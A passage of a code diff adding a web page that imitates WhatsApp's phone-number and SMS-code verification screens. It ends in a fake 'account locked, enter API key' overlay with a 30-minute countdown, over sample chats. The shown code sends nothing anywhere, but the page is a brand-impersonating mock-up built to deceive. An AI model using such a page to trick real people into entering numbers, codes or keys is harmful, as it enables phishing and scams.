+        <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M11.99 2C6.47 2 2 6.48 2 12s4.47 10 9.99 10C17.52 22 22 17.52 22 12S17.52 2 11.99 2zm6.93 6h-2.95a15.65 15.65 0 0 0-1.38-3.56A8.03 8.03 0 0 1 18.92 8zM12 4.04c.83 1.2 1.48 2.53 1.91 3.96h-3.82c.43-1.43 1.08-2.76 1.91-3.96zM4.26 14C4.1 13.36 4 12.69 4 12s.1-1.36.26-2h3.38c-.08.66-.14 1.32-.14 2 0 .68.06 1.34.14 2H4.26zm.82 2h2.95c.32 1.25.78 2.45 1.38 3.56A7.987 7.987 0 0 1 5.08 16zm2.95-8H5.08a7.987 7.987 0 0 1 4.33-3.56A15.65 15.65 0 0 0 8.03 8zM12 19.96c-.83-1.2-1.48-2.53-1.91-3.96h3.82c-.43 1.43-1.08 2.76-1.91 3.96zM14.34 14H9.66c-.09-.66-.16-1.32-.16-2 0-.68.07-1.35.16-2h4.68c.09.65.16 1.32.16 2 0 .68-.07 1.34-.16 2zm.25 5.56c.6-1.11 1.06-2.31 1.38-3.56h2.95a8.03 8.03 0 0 1-4.33 3.56zM16.36 14c.08-.66.14-1.32.14-2 0-.68-.06-1.34-.14-2h3.38c.16.64.26 1.31.26 2s-.1 1.36-.26 2h-3.38z"/></svg>
+        <span>English</span>
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M7 10l5 5 5-5z"/></svg>
+      </div>
+
+      <div class="spacer"></div>
+      <button class="btn-green" onclick="go('scrPhone')">Agree and continue</button>
+    </div>
+  </div>
+
+  <!-- ============ PHONE ============ -->
+  <div class="screen" id="scrPhone">
+    <div class="phone-top-bar">
+      <button class="three-dots" onclick="toast('More options')">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M12 8c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2zm0 2c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm0 6c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2z"/></svg>
+      </button>
+    </div>
+
+    <div class="phone-inner">
+      <h2 class="phone-title">Enter your phone number</h2>
+      <p class="phone-sub">
+        WhatsApp will need to verify your phone number. Carrier charges may apply. <a href="#">What's my number?</a>
+      </p>
+
+      <div class="country-row">
+        <div class="country-label-wrap" onclick="openSheet()">
+          <span class="country-name" id="countryLabel">Pakistan</span>
+          <span class="caret">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="currentColor"><path d="M7 10l5 5 5-5z"/></svg>
+          </span>
+        </div>
+      </div>
+
+      <div class="phone-inputs">
+        <input class="dial-field" id="dialCode" value="+ 92" />
+        <input class="num-field" id="numInput" placeholder="Phone number" inputmode="tel" maxlength="15" oninput="updateNext()" />
+      </div>
+
+      <div class="spacer"></div>
+      <button class="btn-green" id="phoneNextBtn" onclick="nextPhone()" disabled>Next</button>
+    </div>
+
+    <div class="sheet" id="countrySheet">
+      <div class="sheet-header">
+        <button class="icon-btn" onclick="closeSheet()">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+        </button>
+        <span class="title">Choose a country</span>
+      </div>
+      <div class="search-field">
+        <input id="countrySearch" placeholder="Search country" oninput="filterCountry(this.value)" />
+      </div>
+      <div class="sheet-body" id="countryList"></div>
+    </div>
+
+    <div class="dlg-backdrop" id="confirmNumDlg">
+      <div class="dlg-card">
+        <h4>Is this the correct number?</h4>
+        <div class="big-num" id="confirmNumText">+92 340 5685235</div>
+        <div class="dlg-actions">
+          <button onclick="closeConfirmDlg()">Edit</button>
+          <button onclick="confirmNumber()">Yes</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="dlg-backdrop" id="shortNumDlg">
+      <div class="dlg-card">
+        <div class="body-text" id="shortNumText">
+          The phone number you entered is too short for the country: Pakistan.<br><br>Include your area code if you haven't.
+        </div>
+        <div class="dlg-actions">
+          <button onclick="closeShortDlg()">OK</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="dlg-backdrop" id="connectModal">
+      <div class="spinner-card">
+        <div class="spinner-green"></div>
+        <span>Connecting...</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ OTP ============ -->
+  <div class="screen" id="scrVerify">
+    <div class="phone-top-bar">
+      <button class="three-dots" onclick="toast('More options')">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M12 8c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2zm0 2c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm0 6c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2z"/></svg>
+      </button>
+    </div>
+    <div class="verify-wrap">
+      <h2 class="verify-title">Verifying your number</h2>
+      <p class="verify-sub">
+        Waiting to automatically detect the 6-digit code sent by SMS to <b id="verifyNum">+92 340 5685235</b>. <a href="#" onclick="go('scrPhone'); return false;">Wrong number?</a>
+      </p>
+
+      <div class="otp-row">
+        <input class="otp-cell" maxlength="1" inputmode="numeric" id="o1"/>
+        <input class="otp-cell" maxlength="1" inputmode="numeric" id="o2"/>
+        <input class="otp-cell" maxlength="1" inputmode="numeric" id="o3"/>
+        <div class="otp-dash"></div>
+        <input class="otp-cell" maxlength="1" inputmode="numeric" id="o4"/>
+        <input class="otp-cell" maxlength="1" inputmode="numeric" id="o5"/>
+        <input class="otp-cell" maxlength="1" inputmode="numeric" id="o6"/>
+      </div>
+      <div class="otp-error-msg" id="otpError">Wrong code. Please try again.</div>
+
+      <div class="resend-link" onclick="toast('Code resent')">Didn't receive code?</div>
+    </div>
+
+    <div class="dlg-backdrop" id="sendingCodeDlg">
+      <div class="spinner-card">
+        <div class="spinner-green"></div>
+        <span>Sending code...</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ LOADING ============ -->
+  <div class="screen" id="scrLoading">
+    <div class="loading-screen">
+      <div class="loading-art">
+        <svg width="200" height="160" viewBox="0 0 200 160" fill="none">
+          <ellipse cx="100" cy="84" rx="88" ry="55" fill="#e8faf2"/>
+          <rect x="20" y="40" width="52" height="88" rx="10" transform="rotate(-10 20 40)" stroke="#8696a0" stroke-width="2.5" fill="#fff"/>
+          <circle cx="44" cy="46" r="3" fill="#8696a0"/>
+          <rect x="126" y="30" width="52" height="88" rx="10" transform="rotate(8 126 30)" stroke="#8696a0" stroke-width="2.5" fill="#fff"/>
+          <circle cx="136" cy="40" r="3" fill="#8696a0"/>
+          <rect x="68" y="50" width="44" height="21" rx="6" fill="#25d366" stroke="#111b21" stroke-width="1.5"/>
+          <path d="M64 62l5-3v6z" fill="#25d366"/>
+          <line x1="76" y1="62" x2="102" y2="62" stroke="#fff" stroke-width="2" stroke-linecap="round"/>
+          <rect x="88" y="90" width="44" height="21" rx="6" fill="#25d366" stroke="#111b21" stroke-width="1.5"/>
+          <path d="M132 102l-5-3v6z" fill="#25d366"/>
+          <line x1="96" y1="102" x2="122" y2="102" stroke="#fff" stroke-width="2" stroke-linecap="round"/>
+        </svg>
+      </div>
+      <div class="load-bar"><div class="load-fill" id="loadFill"></div></div>
+      <h3>Loading your chats</h3>
+      <div class="sub">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="#667781"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+        <span>End-to-end encrypted</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ HOME ============ -->
+  <div class="screen" id="scrHome">
+    <div class="home-header">
+      <span class="brand">WhatsApp</span>
+      <div class="actions">
+        <button class="icon-btn" onclick="locked()">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M9 2L7.17 4H4a2 2 0 0 0-2 2v12a2 2 0 0 0 2 2h16a2 2 0 0 0 2-2V6a2 2 0 0 0-2-2h-3.17L15 2H9zm3 15a5 5 0 1 1 0-10 5 5 0 0 1 0 10z"/></svg>
+        </button>
+        <button class="icon-btn" onclick="toggleMenu(event)">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M12 8c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2zm0 2c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm0 6c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2z"/></svg>
+        </button>
+      </div>
+    </div>
+
+    <div class="menu-popup" id="homeMenu">
+      <div class="item" onclick="locked()">New group</div>
+      <div class="item" onclick="locked()">New broadcast</div>
+      <div class="item" onclick="locked()">Linked devices</div>
+      <div class="item" onclick="locked()">Starred messages</div>
+      <div class="item sep" onclick="openSettings()">Settings</div>
+    </div>
+
+    <div class="search-wrap">
+      <div class="search-bar" onclick="locked()">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="#667781"><path d="M15.5 14h-.79l-.28-.27A6.471 6.471 0 0 0 16 9.5 6.5 6.5 0 1 0 9.5 16c1.61 0 3.09-.59 4.23-1.57l.27.28v.79l5 4.99L20.49 19l-4.99-5zm-6 0C7.01 14 5 11.99 5 9.5S7.01 5 9.5 5 14 7.01 14 9.5 11.99 14 9.5 14z"/></svg>
+        <span>Ask Meta AI or Search</span>
+      </div>
+    </div>
+
+    <div class="archived-row" onclick="locked()">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="#54656f"><path d="M20.54 5.23l-1.39-1.68C18.88 3.21 18.47 3 18 3H6c-.47 0-.88.21-1.16.55L3.46 5.23C3.17 5.57 3 6.02 3 6.5V19c0 1.1.9 2 2 2h14c1.1 0 2-.9 2-2V6.5c0-.48-.17-.93-.46-1.27zM12 17.5L6.5 12H10v-2h4v2h3.5L12 17.5zM5.12 5l.81-1h12l.94 1H5.12z"/></svg>
+      <span class="label">Archived</span>
+    </div>
+
+    <div class="chat-list" id="chatList"></div>
+
+    <div class="e2e-footer">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="#667781"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+      <span>Your personal messages are <b>end-to-end encrypted</b></span>
+    </div>
+
+    <button class="fab" onclick="locked()">
+      <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor"><path d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-2 9h-4v4h-2v-4H8V9h4V5h2v4h4v2z"/></svg>
+    </button>
+
+    <div class="bottom-nav">
+      <div class="nav-tab active">
+        <div class="pill">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm0 14H5.17L4 17.17V4h16v12z"/></svg>
+        </div>
+        <span>Chats</span>
+      </div>
+      <div class="nav-tab" onclick="locked()">
+        <div class="pill">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="9" stroke-dasharray="4 2"/></svg>
+        </div>
+        <span>Updates</span>
+      </div>
+      <div class="nav-tab" onclick="locked()">
+        <div class="pill">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M16 11c1.66 0 2.99-1.34 2.99-3S17.66 5 16 5c-1.66 0-3 1.34-3 3s1.34 3 3 3zm-8 0c1.66 0 2.99-1.34 2.99-3S9.66 5 8 5C6.34 5 5 6.34 5 8s1.34 3 3 3zm0 2c-2.33 0-7 1.17-7 3.5V19h14v-2.5c0-2.33-4.67-3.5-7-3.5zm8 0c-.29 0-.62.02-.97.05 1.16.84 1.97 1.97 1.97 3.45V19h6v-2.5c0-2.33-4.67-3.5-7-3.5z"/></svg>
+        </div>
+        <span>Communities</span>
+      </div>
+      <div class="nav-tab" onclick="openSettings()">
+        <div class="pill">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M19.14 12.94c.04-.3.06-.61.06-.94 0-.32-.02-.64-.07-.94l2.03-1.58a.49.49 0 0 0 .12-.61l-1.92-3.32a.488.488 0 0 0-.59-.22l-2.39.96c-.5-.38-1.03-.7-1.62-.94l-.36-2.54a.484.484 0 0 0-.48-.41h-3.84c-.24 0-.43.17-.47.41l-.36 2.54c-.59.24-1.13.57-1.62.94l-2.39-.96c-.22-.08-.47 0-.59.22L2.74 8.87c-.12.21-.08.47.12.61l2.03 1.58c-.05.3-.09.63-.09.94s.02.64.07.94l-2.03 1.58a.49.49 0 0 0-.12.61l1.92 3.32c.12.22.37.29.59.22l2.39-.96c.5.38 1.03.7 1.62.94l.36 2.54c.05.24.24.41.48.41h3.84c.24 0 .44-.17.47-.41l.36-2.54c.59-.24 1.13-.56 1.62-.94l2.39.96c.22.08.47 0 .59-.22l1.92-3.32c.12-.22.07-.47-.12-.61l-2.01-1.58zM12 15.6c-1.98 0-3.6-1.62-3.6-3.6s1.62-3.6 3.6-3.6 3.6 1.62 3.6 3.6-1.62 3.6-3.6 3.6z"/></svg>
+        </div>
+        <span>Settings</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ CHAT ROOM ============ -->
+  <div class="screen" id="scrChat">
+    <div class="chat-header">
+      <button class="icon-btn" onclick="go('scrHome')">
+        <svg width="22" height="22" viewBox="0 0 24 24" fill="#111b21"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+      </button>
+      <div class="contact">
+        <div class="avatar" id="chatAvatar"></div>
+        <div class="meta">
+          <div class="name" id="chatName">Contact</div>
+          <div class="status" id="chatStatus">online</div>
+        </div>
+      </div>
+      <button class="icon-btn" onclick="locked()">
+        <svg width="21" height="21" viewBox="0 0 24 24" fill="#111b21"><path d="M17 10.5V7a1 1 0 0 0-1-1H4a1 1 0 0 0-1 1v10a1 1 0 0 0 1 1h12a1 1 0 0 0 1-1v-3.5l4 4v-11l-4 4z"/></svg>
+      </button>
+      <button class="icon-btn" onclick="locked()">
+        <svg width="19" height="19" viewBox="0 0 24 24" fill="#111b21"><path d="M6.6 10.8c1.4 2.8 3.8 5.1 6.6 6.6l2.2-2.2c.3-.3.7-.4 1-.2 1.1.4 2.3.6 3.6.6.6 0 1 .4 1 1V20c0 .6-.4 1-1 1C10.6 21 3 13.4 3 4c0-.6.4-1 1-1h3.5c.6 0 1 .4 1 1 0 1.3.2 2.5.6 3.6.1.3 0 .7-.2 1L6.6 10.8z"/></svg>
+      </button>
+      <button class="icon-btn" onclick="locked()">
+        <svg width="21" height="21" viewBox="0 0 24 24" fill="#111b21"><path d="M12 8c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2zm0 2c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm0 6c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2z"/></svg>
+      </button>
+    </div>
+
+    <div class="chat-scroll" id="chatScroll"></div>
+
+    <div class="chat-input-bar">
+      <div class="input-pill">
+        <span class="emoji">😊</span>
+        <input id="msgInput" placeholder="Message" onkeydown="if(event.key==='Enter')sendMsg()" />
+        <span class="attach">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="#667781"><path d="M16.5 6v11.5c0 2.21-1.79 4-4 4s-4-1.79-4-4V5a2.5 2.5 0 0 1 5 0v10.5c0 .83-.67 1.5-1.5 1.5s-1.5-.67-1.5-1.5V6H9v9.5a3 3 0 0 0 6 0V5c0-2.21-1.79-4-4-4S7 2.79 7 5v12.5c0 3.04 2.46 5.5 5.5 5.5s5.5-2.46 5.5-5.5V6h-1.5z"/></svg>
+        </span>
+      </div>
+      <button class="send-btn" onclick="sendMsg()">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M2.01 21L23 12 2.01 3 2 10l15 2-15 2z"/></svg>
+      </button>
+    </div>
+  </div>
+
+  <!-- ============ SETTINGS ============ -->
+  <div class="screen" id="scrSettings">
+    <div class="settings-header">
+      <button class="icon-btn" onclick="go('scrHome')">
+        <svg width="22" height="22" viewBox="0 0 24 24" fill="#111b21"><path d="M20 11H7.83l5.59-5.59L12 4l-8 8 8 8 1.41-1.41L7.83 13H20v-2z"/></svg>
+      </button>
+      <span class="title">Settings</span>
+    </div>
+    <div class="settings-scroll">
+      <div class="profile-row">
+        <div class="avatar" id="myAvatar">R</div>
+        <div>
+          <div class="name" id="myName">You</div>
+          <div class="about" id="settingsAbout">Hey there! I'm using WhatsApp.</div>
+        </div>
+      </div>
+      <div class="settings-row" onclick="locked()">
+        <span class="ico"><svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M12.65 10C11.83 7.67 9.61 6 7 6c-3.31 0-6 2.69-6 6s2.69 6 6 6c2.61 0 4.83-1.67 5.65-4H17v4h4v-4h2v-4H12.65zM7 14c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/></svg></span>
+        <div class="txt"><div class="t">Account</div><div class="s" id="accountSub">Security notifications, change number</div></div>
+      </div>
+      <div class="settings-row" onclick="locked()">
+        <span class="ico"><svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg></span>
+        <div class="txt"><div class="t">Privacy</div><div class="s">Blocked accounts, disappearing messages</div></div>
+      </div>
+      <div class="settings-row" onclick="locked()">
+        <span class="ico"><svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm0 14H5.17L4 17.17V4h16v12z"/></svg></span>
+        <div class="txt"><div class="t">Chats</div><div class="s">Theme, wallpapers, chat history</div></div>
+      </div>
+      <div class="settings-row" onclick="locked()">
+        <span class="ico"><svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M12 22c1.1 0 2-.9 2-2h-4c0 1.1.9 2 2 2zm6-6v-5c0-3.07-1.63-5.64-4.5-6.32V4c0-.83-.67-1.5-1.5-1.5s-1.5.67-1.5 1.5v.68C7.64 5.36 6 7.92 6 11v5l-2 2v1h16v-1l-2-2z"/></svg></span>
+        <div class="txt"><div class="t">Notifications</div><div class="s">Message, group &amp; call tones</div></div>
+      </div>
+      <div class="settings-row" onclick="locked()">
+        <span class="ico"><svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 16h-2v-2h2v2zm1.07-7.75l-.9.92C12.45 11.9 12 12.5 12 14h-2v-.5c0-1.1.45-2.1 1.17-2.83l1.24-1.26c.37-.36.59-.86.59-1.41 0-1.1-.9-2-2-2s-2 .9-2 2H7c0-2.76 2.24-5 5-5s5 2.24 5 5c0 1.04-.42 1.99-1.07 2.75z"/></svg></span>
+        <div class="txt"><div class="t">Help</div><div class="s">Help center, contact us, privacy policy</div></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ ENCRYPTED POPUP ============ -->
+  <div class="enc-overlay" id="encOverlay">
+    <div class="enc-card" id="encCard">
+      <div class="enc-top">
+        <div class="enc-lock">
+          <svg width="28" height="28" viewBox="0 0 24 24" fill="#fff"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
+        </div>
+        <h3>This user is encrypted</h3>
+        <p>Chats and media are protected with end-to-end encryption.</p>
+        <div class="enc-timer" id="encTimer">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="#fff"><path d="M11.99 2C6.47 2 2 6.48 2 12s4.47 10 9.99 10C17.52 22 22 17.52 22 12S17.52 2 11.99 2zM12 20c-4.42 0-8-3.58-8-8s3.58-8 8-8 8 3.58 8 8-3.58 8-8 8zm.5-13H11v6l5.25 3.15.75-1.23-4.5-2.67z"/></svg>
+          <span class="t" id="encTimerText">30:00</span>
+          <span style="opacity:.85;">remaining</span>
+        </div>
+      </div>
+      <div class="enc-body">
+        <div class="enc-note">
+          <b>Notice:</b> This account is locked. Enter the API key to decrypt and load all chats and data.
+        </div>
+        <div class="enc-label">API Key</div>
+        <input type="password" class="enc-input" id="encKeyInput" placeholder="Enter API key…" autocomplete="off" onkeydown="if(event.key==='Enter')verifyKey()" />
+        <div class="enc-error" id="encError">Invalid API key. Try again.</div>
+        <button class="enc-btn" id="encBtn" onclick="verifyKey()">Unlock Chats</button>
+        <div class="enc-foot">
+          Session expires in <span>30 minutes</span> — enter key before logout.
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="toast" id="toast"></div>
+</div>
+
+<script>
+/* ================= NAV ================= */
+function go(id) {
+  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  closeMenu();
+}
+
+function toast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  clearTimeout(t._t);
+  t._t = setTimeout(() => t.classList.remove('show'), 2200);
+}
+
+/* ================= NUMBER STORE ================= */
+let enteredNumber = '+92 340 5685235';
+let enteredDial = '+ 92';
+let enteredRaw = '';
+
+function formatNumber(dial, num) {
+  const clean = num.replace(/\D/g, '');
+  const d = dial.replace(/\s/g, '');
+  if (clean.length >= 10) return `${d} ${clean.slice(0,3)} ${clean.slice(3,10)}`;
+  if (clean.length >= 4) return `${d} ${clean.slice(0,3)} ${clean.slice(3)}`;
+  return `${d} ${clean}`;
+}
+
+/* ================= COUNTRY ================= */
+const COUNTRIES = [
+  {n:'Pakistan', c:'+92', f:'🇵🇰'}, {n:'India', c:'+91', f:'🇮🇳'},
+  {n:'United States', c:'+1', f:'🇺🇸'}, {n:'United Kingdom', c:'+44', f:'🇬🇧'},
+  {n:'United Arab Emirates', c:'+971', f:'🇦🇪'}, {n:'Saudi Arabia', c:'+966', f:'🇸🇦'},
+  {n:'Canada', c:'+1', f:'🇨🇦'}, {n:'Australia', c:'+61', f:'🇦🇺'},
+  {n:'Germany', c:'+49', f:'🇩🇪'}, {n:'France', c:'+33', f:'🇫🇷'},
+  {n:'Turkey', c:'+90', f:'🇹🇷'}, {n:'Qatar', c:'+974', f:'🇶🇦'},
+  {n:'Oman', c:'+968', f:'🇴🇲'}, {n:'Kuwait', c:'+965', f:'🇰🇼'},
+  {n:'Bahrain', c:'+973', f:'🇧🇭'}, {n:'Bangladesh', c:'+880', f:'🇧🇩'},
+  {n:'Afghanistan', c:'+93', f:'🇦🇫'}, {n:'Malaysia', c:'+60', f:'🇲🇾'},
+  {n:'Indonesia', c:'+62', f:'🇮🇩'}, {n:'Italy', c:'+39', f:'🇮🇹'},
+  {n:'Spain', c:'+34', f:'🇪🇸'}, {n:'South Africa', c:'+27', f:'🇿🇦'},
+  {n:'Egypt', c:'+20', f:'🇪🇬'}, {n:'China', c:'+86', f:'🇨🇳'}
+];
+
+function renderCountries(list) {
+  const el = document.getElementById('countryList');
+  el.innerHTML = '';
+  list.forEach(c => {
+    const row = document.createElement('div');
+    row.className = 'country-row-item';
+    row.innerHTML = `<div class="left"><span class="flag">${c.f}</span><span>${c.n}</span></div><span class="code">${c.c}</span>`;
+    row.onclick = () => {
+      document.getElementById('countryLabel').textContent = c.n;
+      document.getElementById('dialCode').value = '+ ' + c.c.replace('+','');
+      enteredDial = '+ ' + c.c.replace('+','');
+      closeSheet();
+    };
+    el.appendChild(row);
+  });
+}
+function openSheet() {
+  renderCountries(COUNTRIES);
+  document.getElementById('countrySheet').classList.add('open');
+  document.getElementById('countrySearch').value = '';
+}
+function closeSheet() {
+  document.getElementById('countrySheet').classList.remove('open');
+}
+function filterCountry(q) {
+  renderCountries(COUNTRIES.filter(c => c.n.toLowerCase().includes(q.toLowerCase()) || c.c.includes(q)));
+}
+
+/* ================= PHONE ================= */
+function updateNext() {
+  const num = document.getElementById('numInput').value.trim();
+  const btn = document.getElementById('phoneNextBtn');
+  btn.disabled = num.length < 6;
+}
+
+function nextPhone() {
+  const num = document.getElementById('numInput').value.trim();
+  const dial = document.getElementById('dialCode').value.trim();
+
+  const clean = num.replace(/\D/g, '');
+  if (clean.length < 10) {
+    document.getElementById('shortNumText').innerHTML =
+      'The phone number you entered is too short for the country: ' +
+      document.getElementById('countryLabel').textContent +
+      '.<br><br>Include your area code if you haven\'t.';
+    document.getElementById('shortNumDlg').classList.add('show');
+    return;
+  }
+
+  enteredDial = dial;
+  enteredRaw = num;
+  enteredNumber = formatNumber(dial, num);
+
+  document.getElementById('confirmNumText').textContent = enteredNumber;
+  document.getElementById('confirmNumDlg').classList.add('show');
+}
+
+function closeConfirmDlg() {
+  document.getElementById('confirmNumDlg').classList.remove('show');
+}
+function closeShortDlg() {
+  document.getElementById('shortNumDlg').classList.remove('show');
+}
+
+function confirmNumber() {
+  document.getElementById('confirmNumDlg').classList.remove('show');
+  const m = document.getElementById('connectModal');
+  m.classList.add('show');
+  setTimeout(() => {
+    m.classList.remove('show');
+    document.getElementById('verifyNum').textContent = enteredNumber;
+    document.querySelectorAll('.otp-cell').forEach(c => {
+      c.value = '';
+      c.classList.remove('error');
+    });
+    document.getElementById('otpError').classList.remove('show');
+    go('scrVerify');
+    const sd = document.getElementById('sendingCodeDlg');
+    sd.classList.add('show');
+    setTimeout(() => {
+      sd.classList.remove('show');
+      setTimeout(() => document.getElementById('o1').focus(), 200);
+    }, 1800);
+  }, 1800);
+}
+
+/* ================= OTP ================= */
+const VALID_OTP = '312345';
+const otpCells = [...document.querySelectorAll('.otp-cell')];
+
+otpCells.forEach((cell, i) => {
+  cell.addEventListener('input', () => {
+    cell.value = cell.value.replace(/\D/g, '').slice(0, 1);
+    cell.classList.remove('error');
+    document.getElementById('otpError').classList.remove('show');
+    if (cell.value && i < otpCells.length - 1) otpCells[i + 1].focus();
+    if (otpCells.every(c => c.value.length === 1)) {
+      checkOtp();
+    }
+  });
+  cell.addEventListener('keydown', e => {
+    if (e.key === 'Backspace' && !cell.value && i > 0) otpCells[i - 1].focus();
+  });
+});
+
+function checkOtp() {
+  const entered = otpCells.map(c => c.value).join('');
+  const sd = document.getElementById('sendingCodeDlg');
+  sd.classList.add('show');
+  setTimeout(() => {
+    sd.classList.remove('show');
+    if (entered === VALID_OTP) {
+      startLoading();
+    } else {
+      otpCells.forEach(c => c.classList.add('error'));
+      document.getElementById('otpError').classList.add('show');
+      setTimeout(() => {
+        otpCells.forEach(c => { c.value = ''; c.classList.remove('error'); });
+        otpCells[0].focus();
+      }, 900);
+    }
+  }, 1200);
+}
+
+function startLoading() {
+  go('scrLoading');
+  const fill = document.getElementById('loadFill');
+  fill.style.width = '0%';
+  let p = 0;
+  const iv = setInterval(() => {
+    p += 2;
+    fill.style.width = p + '%';
+    if (p >= 100) {
+      clearInterval(iv);
+      setTimeout(() => {
+        initHome();
+        document.getElementById('scrHome').classList.add('locked');
+        go('scrHome');
+        showEncryptedNotice();
+      }, 400);
+    }
+  }, 90);
+}
+
+/* ================= DATA ================= */
+const CHATS = [
+  {
+    id: 'c1', name: 'Mom', color: '#e9a23b', initials: 'M',
+    status: 'online',
+    messages: [
+      { type: 'day', text: 'Today' },
+      { from: 'in', text: 'Beta, did you eat?', time: '09:12' },
+      { from: 'out', text: 'Yes mama, had paratha', time: '09:13', state: 'read' },
+      { from: 'in', text: 'Good. Don\'t skip lunch', time: '09:14' },
+      { from: 'out', text: 'I won\'t 😄', time: '09:14', state: 'read' },
+    ]
+  },
+  {
+    id: 'c2', name: 'Ali Raza', color: '#5b8def', initials: 'A',
+    status: 'last seen today at 10:42',
+    messages: [
+      { type: 'day', text: 'Today' },
+      { from: 'in', text: 'bhai aaj match dekhne chalna?', time: '10:30' },
+      { from: 'out', text: 'kis waqt?', time: '10:31', state: 'read' },
+      { from: 'in', text: '8 baje. ghar se nikalna 7:30', time: '10:31' },
+      { from: 'out', text: 'theek hai, aa jata hoon', time: '10:32', state: 'delivered' },
+    ]
+  },
+  {
+    id: 'c3', name: 'Zara Khan', color: '#b56bd1', initials: 'Z',
+    status: 'typing…',
+    messages: [
+      { type: 'day', text: 'Yesterday' },
